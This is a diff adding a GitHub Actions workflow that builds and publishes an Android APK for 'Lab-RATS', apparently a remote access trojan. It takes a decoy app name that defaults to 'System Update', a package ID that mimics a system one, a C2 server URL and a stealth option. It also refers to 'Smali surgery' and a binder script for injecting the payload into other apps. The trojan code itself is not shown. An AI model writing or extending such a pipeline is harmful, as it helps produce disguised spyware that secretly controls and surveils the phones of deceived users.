@@ -1,0 +1,103 @@
+name: Build Lab-RATS APK
+on:
+  workflow_dispatch:
+    inputs:
+      app_name:
+        description: "App name shown to user (decoy)"
+        required: true
+        default: "System Update"
+      package_id:
+        description: "Android package ID"
+        required: true
+        default: "com.android.sysupdate"
+      c2_url:
+        description: "C2 URL (your Render instance)"
+        required: true
+      stealth:
+        description: "Stealth mode (true/false)"
+        required: false
+        default: "true"
+
+env:
+  BUILD_NONINTERACTIVE: "1"
+
+permissions:
+  contents: write
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    timeout-minutes: 45
+
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Set up JDK 17
+        uses: actions/setup-java@v4
+        with:
+          distribution: temurin
+          java-version: "17"
+
+      - name: Set up Android SDK
+        uses: android-actions/setup-android@v4
+
+      - name: Install Android packages
+        run: |
+          yes | sdkmanager --licenses > /dev/null 2>&1 || true
+          sdkmanager "platforms;android-34" "build-tools;34.0.0" "platform-tools"
+          echo "ANDROID_HOME=$ANDROID_HOME"
+          java -version
+
+      - name: Set up Python 3.11
+        uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+
+      - name: Install Python deps (for Smali surgery / binder.py)
+        run: |
+          python3 -m pip install --upgrade pip
+          pip install requests || true
+
+      - name: Prep build scripts
+        run: |
+          chmod +x apk-builder/build.sh 2>/dev/null || true
+          chmod +x gradlew 2>/dev/null || true
+          chmod +x apk-builder/build-ci.sh 2>/dev/null || true
+
+      - name: Export build env
+        run: |
+          echo "APP_NAME=${{ github.event.inputs.app_name }}"     >> $GITHUB_ENV
+          echo "PACKAGE_ID=${{ github.event.inputs.package_id }}" >> $GITHUB_ENV
+          echo "C2_URL=${{ github.event.inputs.c2_url }}"         >> $GITHUB_ENV
+          echo "STEALTH=${{ github.event.inputs.stealth }}"       >> $GITHUB_ENV
+
+      - name: Run build
+        working-directory: apk-builder
+        run: bash ./build-ci.sh
+
+      - name: Find produced APKs
+        id: findapk
+        run: |
+          find .. -name '*.apk' -type f 2>/dev/null | tee /tmp/apks.txt
+          if [ ! -s /tmp/apks.txt ]; then
+            echo "::error::No APK produced by build"
+            exit 1
+          fi
+          echo "APK=$(head -n1 /tmp/apks.txt)" >> $GITHUB_OUTPUT
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: lab-rats-apk-${{ github.run_number }}
+          path: ${{ steps.findapk.outputs.APK }}
+          retention-days: 30
+
+      - name: Create draft release
+        if: github.event_name == 'workflow_dispatch'
+        uses: softprops/action-gh-release@v2
+        with:
+          tag_name: apk-build-${{ github.run_number }}
+          name: Lab-RATS APK build ${{ github.run_number }}
+          files: ${{ steps.findapk.outputs.APK }}
+          draft: true
